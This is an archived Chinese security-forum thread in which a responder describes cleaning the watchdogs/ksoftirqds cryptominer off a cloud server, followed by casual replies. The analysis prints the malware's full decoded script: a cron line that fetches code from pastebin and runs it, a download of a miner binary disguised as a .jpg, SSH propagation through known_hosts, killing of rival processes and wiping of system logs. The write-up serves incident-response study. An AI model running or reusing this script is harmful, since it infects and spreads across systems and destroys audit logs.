@@ -1,0 +1,148 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>应急响应-挖矿病毒watchdogs &amp; ksoftirqds · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>应急响应-挖矿病毒watchdogs &amp; ksoftirqds</h1>
+<div class="summary">2019-05-15　·　10 条回复　·　3,955 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-05-15 19:41</time><a href="#p1" class="number">#1</a></div><div class="text"><h2>问题描述</h2>
+<p>用户反馈阿里云服务器中了病毒，云平台监控到服务器CPU利用率一直呈100%状态，系统下检查计划任务中有个删除不掉的异常任务，系统下部分应用进程被隐藏了，通过相关命令查询不到信息，需要我方对服务器进行排查，解决上述问题。</p>
+<h2>排查思路</h2>
+<h3>登陆服务器</h3>
+<p>2019年5月15日上午9点通过远程连接工具登陆存在问题的服务器，进行问题定位与排查。</p>
+<h3>检查网络连接</h3>
+<p>查看服务器当前网络连接状态，未发现异常截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/1/13702d2106d85a84b29fa94c7773109cc4fea70f.png" title="图片 1.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 1" loading="lazy" src="../../../uploads/default/original/2X/1/13702d2106d85a84b29fa94c7773109cc4fea70f.png" width="690"></a></div>
+<h3>检查系统进程</h3>
+<p>查看系统进程，未发现占用CPU大量资源的异常进程。截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/c/c8247549c0e09b674f11830a4b0fbbd35a1cb02e.png" title="图片 2.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 2" loading="lazy" src="../../../uploads/default/original/2X/c/c8247549c0e09b674f11830a4b0fbbd35a1cb02e.png" width="589"></a></div>
+<h3>检查开机启动</h3>
+<p>检查开机启动加载项，发现启动项中存在异常信息，主要怀疑netdns和watchdogs两个项。截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/7/7b77d2519049153c5a473dd07527f424d1da675d.png" title="图片 3.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 3" loading="lazy" src="../../../uploads/default/original/2X/7/7b77d2519049153c5a473dd07527f424d1da675d.png" width="690"></a></div>
+<p>查看系统下计划任务，发现存在一个可疑的任务。截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/a/aace12fe7da13be3af80870d22c428529788e6fd.png" title="图片 4.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 4" loading="lazy" src="../../../uploads/default/original/2X/a/aace12fe7da13be3af80870d22c428529788e6fd.png" width="690"></a></div><br>
+可疑的计划任务内容如下：
+<pre><code>*/15 * * * * (curl -fsSL https://pastebin.com/raw/sByq0rym||wget -q -O- https://pastebin.com/raw/sByq0rym)|sh
+</code></pre>
+<h3>检查登陆信息</h3>
+<p>查看系统远程登陆服务器的历史记录，连接成功截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/c/c717691f40d6a72b22cff4106b0a2836dfb36e61.png" title="图片 5.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 5" loading="lazy" src="../../../uploads/default/original/2X/c/c717691f40d6a72b22cff4106b0a2836dfb36e61.png" width="670"></a></div><br>
+查看系统远程登陆服务器的历史记录，连接失败截图信息如下：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/e/e7ecb75cc0df28407e231c1b1da97be2a113ee96.png" title="图片 6.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 6" loading="lazy" src="../../../uploads/default/original/2X/e/e7ecb75cc0df28407e231c1b1da97be2a113ee96.png" width="524"></a></div>
+<h3>查看系统登陆历史信息截图</h3>
+<p>发现来自中国山东青岛的一个可疑IP:47.104.179.47在2月17日有多次异常登陆请求信息均未成功。截图信息如下：</p>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/4/47f53b4411a4636ef0f88a01f661ef8be4505baf.png" title="图片 7.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 7" loading="lazy" src="../../../uploads/default/original/2X/4/47f53b4411a4636ef0f88a01f661ef8be4505baf.png" width="690"></a></div>
+<h3>检查系统账号</h3>
+<p>检查系统下是否存在异常账号，发现两个账号名称分别为liugang和shs，判断为用户自行创建账号。截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/6/6488595311e544891edf49dc062727de9c4535f1.png" title="图片 8.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 8" loading="lazy" src="../../../uploads/default/original/2X/6/6488595311e544891edf49dc062727de9c4535f1.png" width="690"></a></div>
+<h3>检查系统日志</h3>
+<p>检查系统日志，截图信息如下：</p>
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/8/8774193826beae926851b332bd13a8627794f225.png" title="图片 9.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 9" loading="lazy" src="../../../uploads/default/original/2X/8/8774193826beae926851b332bd13a8627794f225.png" width="683"></a></div>
+<h2>问题处理</h2>
+<h2>第一步 计划任务分析</h2>
+<p>首先查看系统存在的异常计划任务，对其进行删除操作，该任务在被删除后会自动重新生成。<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/d/dbe087cfe9edf77cfaf2724c25205fcffeabbeb2.png" title="图片 11.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 11" loading="lazy" src="../../../uploads/default/original/2X/d/dbe087cfe9edf77cfaf2724c25205fcffeabbeb2.png" width="690"></a></div><br>
+复制计划任务中的URL链接“<code>https://pastebin.com/raw/sByq0rym</code>”，打开浏览器粘贴该链接，获取到信息如下：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/7/75833f26327875d63dd4301df0def1bb1a4e16da.png" title="图片 12.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 12" loading="lazy" src="../../../uploads/default/original/2X/7/75833f26327875d63dd4301df0def1bb1a4e16da.png" width="690"></a></div><br>
+复制网页中显示的URL链接“<code>https://pastebin.com/raw/tqJjUD9d</code>”，打开浏览器粘贴该链接，获取到信息如下：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/6/6bf764147f450c0c985a6dd00cff2de78d0cc89e.png" title="图片 13.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 13" loading="lazy" src="../../../uploads/default/original/2X/6/6bf764147f450c0c985a6dd00cff2de78d0cc89e.png" width="690"></a></div><br>
+在网页中看到<code>base64</code>位编码程序，打开<code>base64</code>解密工具，将获取到的base64加密信息全部复制并粘贴到Base64编码中，解码后即可看到脚本信息如下：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/7/7f0468cfebd94143ca87ad579ec1c91ba595e822.png" title="图片 14.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 14" loading="lazy" src="../../../uploads/default/original/2X/7/7f0468cfebd94143ca87ad579ec1c91ba595e822.png" width="646"></a></div><br>
+详细运行脚本信息如下：
+<pre><code>export PATH=$PATH:/bin:/usr/bin:/sbin:/usr/local/bin:/usr/sbin
+
+echo "*/10 * * * * (curl -fsSL https://pastebin.com/raw/sByq0rym||wget -q -O- https://pastebin.com/raw/sByq0rym)|sh" | crontab -
+
+ps auxf|grep -v grep|grep "xmr" | awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "xig" | awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "ddgs" | awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "qW3xT" | awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "t00ls.ru" | awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "sustes" | awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "hashfish" | awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "thisxxs"|awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "/usr/bin/.sshd"|awk '{print $2}'|xargs kill -9
+ps auxf|grep -v grep|grep "kworkerds" | awk '{print $2}'|xargs kill -9
+p=$(ps auxf|grep -v grep|grep ksoftirqds|wc -l)
+if [ ${p} -eq 0 ];then
+    ps auxf|grep -v grep | awk '{if($3&gt;=80.0) print $2}'| xargs kill -9
+fi
+if [ -e "/tmp/gates.lod" ]; then
+    rm -rf $(readlink /proc/$(cat /tmp/gates.lod)/exe)
+    kill -9 $(cat /tmp/gates.lod)
+    rm -rf $(readlink /proc/$(cat /tmp/moni.lod)/exe)
+    kill -9 $(cat /tmp/moni.lod)
+    rm -rf /tmp/{gates,moni}.lod
+fi
+
+if [ ! -f "/tmp/.lsdpid" ]; then
+    ARCH=$(uname -i)
+    if [ ${ARCH}x = "x86_64x" ]; then
+        (curl -fsSL http://thyrsi.com/t6/671/1550236607x2918527038.jpg -o /tmp/watchdogs||wget -q http://thyrsi.com/t6/671/1550236607x2918527038.jpg -O /tmp/watchdogs) &amp;&amp; chmod +x /tmp/watchdogs
+    elif [ ${ARCH}x = "i386x" ]; then
+        (curl -fsSL http://thyrsi.com/t6/671/1550236644x2918527038.jpg -o /tmp/watchdogs||wget -q http://thyrsi.com/t6/671/1550236644x2918527038.jpg -O /tmp/watchdogs) &amp;&amp; chmod +x /tmp/watchdogs
+    else
+        (curl -fsSL http://thyrsi.com/t6/671/1550236644x2918527038.jpg -o /tmp/watchdogs||wget -q http://thyrsi.com/t6/671/1550236644x2918527038.jpg -O /tmp/watchdogs) &amp;&amp; chmod +x /tmp/watchdogs
+    fi
+        nohup /tmp/watchdogs &gt;/dev/null 2&gt;&amp;1 &amp;
+elif [ ! -f "/proc/$(cat /tmp/.lsdpid)/stat" ]; then
+    ARCH=$(uname -i)
+    if [ ${ARCH}x = "x86_64x" ]; then
+        (curl -fsSL http://thyrsi.com/t6/671/1550236607x2918527038.jpg -o /tmp/watchdogs||wget -q http://thyrsi.com/t6/671/1550236607x2918527038.jpg -O /tmp/watchdogs) &amp;&amp; chmod +x /tmp/watchdogs
+    elif [ ${ARCH}x = "i386x" ]; then
+        (curl -fsSL http://thyrsi.com/t6/671/1550236644x2918527038.jpg -o /tmp/watchdogs||wget -q http://thyrsi.com/t6/671/1550236644x2918527038.jpg -O /tmp/watchdogs) &amp;&amp; chmod +x /tmp/watchdogs
+    else
+        (curl -fsSL http://thyrsi.com/t6/671/1550236644x2918527038.jpg -o /tmp/watchdogs||wget -q http://thyrsi.com/t6/671/1550236644x2918527038.jpg -O /tmp/watchdogs) &amp;&amp; chmod +x /tmp/watchdogs
+    fi
+        nohup /tmp/watchdogs &gt;/dev/null 2&gt;&amp;1 &amp;
+fi
+
+if [ -f /root/.ssh/known_hosts ] &amp;&amp; [ -f /root/.ssh/id_rsa.pub ]; then
+  for h in $(grep -oE "\b([0-9]{1,3}\.){3}[0-9]{1,3}\b" /root/.ssh/known_hosts); do ssh -oBatchMode=yes -oConnectTimeout=5 -oStrictHostKeyChecking=no $h '(curl -fsSL https://pastebin.com/raw/sByq0rym||wget -q -O- https://pastebin.com/raw/sByq0rym)|sh &gt;/dev/null 2&gt;&amp;1 &amp;' &amp; done
+fi
+
+echo 0&gt;/var/spool/mail/root
+echo 0&gt;/var/log/wtmp
+echo 0&gt;/var/log/secure
+echo 0&gt;/var/log/cron
+#
+#
+</code></pre>
+<pre><code>通过对该脚本进行分析，确认该脚本为挖矿病毒程序脚本。
+</code></pre>
+<h3>第二步 系统进程分析</h3>
+<p>查看系统下<code>CPU</code>进程，输入<code>top</code>命令后看不到占用<code>CPU</code>资源较多的进程，怀疑是进程被隐藏或者命令被替换了。截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/7/7f0468cfebd94143ca87ad579ec1c91ba595e822.png" title="图片 14.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 14" loading="lazy" src="../../../uploads/default/original/2X/7/7f0468cfebd94143ca87ad579ec1c91ba595e822.png" width="646"></a></div><br>
+首先排查<code>/tmp</code>文件夹，通过发现<code>/tmp</code>文件夹下存在一个异常文件名称为“<code>lsdpid</code>”的隐藏文件，查看“<code>lsdpid</code>”文件内容获取到一个数字<code>21448</code>，通过反查<code>21448</code>获取到该数字是由“<code>/tmp/watchdogs</code>”文件生成，而此时watchdogs文件已被病毒程序自动删除。截图如下：
+<p></p><div class=""><a class="photo" href="../../../uploads/default/original/2X/1/1188fea06fb41b481d8aa8b32fdafa7ca6e48420.png" title="图片 16.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 16" loading="lazy" src="../../../uploads/default/original/2X/1/1188fea06fb41b481d8aa8b32fdafa7ca6e48420.png" width="690"></a></div><br>
+结束“<code>lsdpid</code>”所产生的<code>21448</code>进程操作。截图如下：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/0/0006be82fa33a35c666267e75194e4669552baf7.png" title="图片 18.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 18" loading="lazy" src="../../../uploads/default/original/2X/0/0006be82fa33a35c666267e75194e4669552baf7.png" width="690"></a></div>
+<p>在结束<code>21448</code>异常进程后，输入<code>top</code>命令显示系统进程，显示挖矿进程信息。截图如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/0/0006be82fa33a35c666267e75194e4669552baf7.png" title="图片 18.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 18" loading="lazy" src="../../../uploads/default/original/2X/0/0006be82fa33a35c666267e75194e4669552baf7.png" width="690"></a></div>
+<h3>第三步 删除异常任务</h3>
+<p>检查开机启动项文件，发现两个异常启动文件项分别是：netdns和watchdogs。截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/7/7b77d2519049153c5a473dd07527f424d1da675d.png" title="图片 3.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 3" loading="lazy" src="../../../uploads/default/original/2X/7/7b77d2519049153c5a473dd07527f424d1da675d.png" width="690"></a></div>
+<p>查看启动项文件，发现异常配置参数。截图信息如下：<br>
+</p><div class=""><a class="photo" href="../../../uploads/default/original/2X/a/adaf69d6d14390186a619172e520ac5127a4e15f.png" title="图片 21.png" rel="noopener noreferrer nofollow ugc"><img alt="图片 21" loading="lazy" src="../../../uploads/default/original/2X/a/adaf69d6d14390186a619172e520ac5127a4e15f.png" width="540"></a></div><br>
+结速掉“<code>lsdpid</code>”文件中显示的进程号后，即可看到挖矿病毒进程，将挖矿病毒进程结束。截图信息如下：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/8/8a6e90382b0e0c5a3e0d42d41b6467f0fd282a2a.png" title="2.png" rel="noopener noreferrer nofollow ugc"><img alt="2" loading="lazy" src="../../../uploads/default/original/2X/8/8a6e90382b0e0c5a3e0d42d41b6467f0fd282a2a.png" width="690"></a></div><br>
+删除异常文件“<code>lsdpid</code>”，查看计划任务未重新生成。截图如下：<br>
+<div class=""><a class="photo" href="../../../uploads/default/original/2X/4/4f16769c66b1c434bdd5f76f57a69c4f3561cd60.png" title="1.png" rel="noopener noreferrer nofollow ugc"><img alt="1" loading="lazy" src="../../../uploads/default/original/2X/4/4f16769c66b1c434bdd5f76f57a69c4f3561cd60.png" width="690"></a></div>
+<h3>安全建议</h3>
+<p>通过问题排查，发现系统存在一些问题，提出如下安全建议：</p>
+<ol>
+<li>关闭不必要操作系统服务及应用端口，防止来自互联网的恶意攻击；</li>
+<li>对互联网映射内部服务器时，只开放必要访问的端口，端口映射规则尽可能细化；</li>
+<li>限制服务器管理人员远程登陆管理地址，防止管理员以外恶意地址进行登陆；</li>
+<li>关于Redis服务可能引起的安全问题原因如下：<br>
+（1）	Redis没有设置密码；<br>
+（2）	Redis使用默认账号root；<br>
+（3）	Redis端口暴露在公网；<br>
+（4）	Redis没有限制访问IP。</li>
+</ol></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>1</span></div></article><article id="p2" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/e/ec8d4161a35a4861273b739725cf314b901d7677.png" alt=""><a class="author" href="../../../archive.html?author=TrojanAZhen">TrojanAZhen</a><time class="stamp">2019-05-15 22:58</time><a href="#p2" class="number">#2</a></div><div class="text"><p><strong>redis不设密码，在公网裸奔也是6</strong></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p3" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/e/ec8d4161a35a4861273b739725cf314b901d7677.png" alt=""><a class="author" href="../../../archive.html?author=TrojanAZhen">TrojanAZhen</a><time class="stamp">2019-05-15 22:59</time><a href="#p3" class="number">#3</a></div><div class="text"><p><strong>想当初我们公司的服务器让人家不知道怎么撞到了同事的ssh密码，之后挖了一周的矿，kill了半天，才发现root的ssh连接没kill，当初还以为遇见真大佬了……</strong></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p4" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-05-15 23:06</time><a href="#p4" class="number">#4</a></div><div class="text"><p>今天17个挖矿单，应急到吐</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p3">↩ 回复 #3</a></div></article><article id="p5" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-05-15 23:06</time><a href="#p5" class="number">#5</a></div><div class="text"><p>尼玛的，搞得我现在还在应急</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p4">↩ 回复 #4</a></div></article><article id="p6" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/e/ec8d4161a35a4861273b739725cf314b901d7677.png" alt=""><a class="author" href="../../../archive.html?author=TrojanAZhen">TrojanAZhen</a><time class="stamp">2019-05-15 23:14</time><a href="#p6" class="number">#6</a></div><div class="text"><p><strong>小公司的运维都这么辣鸡的么… … 都喜欢公网裸奔?</strong></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p5">↩ 回复 #5</a></div></article><article id="p7" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/e/ec8d4161a35a4861273b739725cf314b901d7677.png" alt=""><a class="author" href="../../../archive.html?author=TrojanAZhen">TrojanAZhen</a><time class="stamp">2019-05-15 23:16</time><a href="#p7" class="number">#7</a></div><div class="text"><p><em>用户反馈阿里云服务器中了病毒</em> 😆😆😆 <strong>骚不骚，阿里的服务器若想不被挖矿，得买它的那个什么安全的鬼东西</strong></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p5">↩ 回复 #5</a></div></article><article id="p8" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-05-15 23:19</time><a href="#p8" class="number">#8</a></div><div class="text"><p>报告写的夸张一点，用户才信啊</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p6">↩ 回复 #6</a></div></article><article id="p9" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/e/ec8d4161a35a4861273b739725cf314b901d7677.png" alt=""><a class="author" href="../../../archive.html?author=TrojanAZhen">TrojanAZhen</a><time class="stamp">2019-05-15 23:20</time><a href="#p9" class="number">#9</a></div><div class="text"><p><strong>好骚啊，我们这公司被挖矿都自己解决… … 跟我关系好的那个同事，安全意识贼高</strong></p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p8">↩ 回复 #8</a></div></article><article id="p10" class="post"><div class="posthead"><span class="av" aria-hidden="true" style="background:hsl(144 45% 37%)">P</span><a class="author" href="../../../archive.html?author=Pig">Pig</a><time class="stamp">2019-05-23 10:23</time><a href="#p10" class="number">#10</a></div><div class="text"><p>为什么看不到截图</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article><article id="p11" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/2X/6/61b6fd75312f5e131b51c4488bd0a8d6b4699a7e.jpeg" alt=""><a class="author" href="../../../archive.html?author=StarkChristmas">StarkChristmas</a><time class="stamp">2019-06-02 20:05</time><a href="#p11" class="number">#11</a></div><div class="text"><p>抱歉，最近有点忙，今天刚好有时间把图补上了，大佬慢享用 /滑稽</p></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span><a class="navlink" href="#p10">↩ 回复 #10</a></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
